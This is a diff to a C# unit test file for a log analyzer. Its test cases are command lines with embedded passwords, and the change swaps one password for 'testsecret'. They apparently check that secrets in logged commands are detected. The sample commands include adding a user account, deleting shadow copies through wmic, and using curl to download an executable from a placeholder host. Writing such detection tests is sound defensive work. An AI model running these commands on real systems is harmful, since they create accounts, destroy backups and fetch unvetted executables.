@@ -169,7 +169,7 @@ namespace LogAnalyzer.UI.Tests
         [InlineData("net user ana Parola1! /add -p secret x", "secret")]
         [InlineData("wmic /node:srv /user:ana /password:secret shadowcopy delete", "secret")]
         [InlineData("tool -pw \"secret word\" x", "secret")]
-        [InlineData("curl -u ana:secret https://example.invalid/a.exe -o a.exe", "secret")]
+        [InlineData("curl -u ana:testsecret https://example.invalid/a.exe -o a.exe", "secret")]
         [InlineData("curl https://ana:secret@example.invalid/a.exe -o a.exe", "secret")]
         [InlineData("$p = ConvertTo-SecureString 'secret' -AsPlainText -Force", "secret")]
         [InlineData("net user ana secret /add", "secret")]
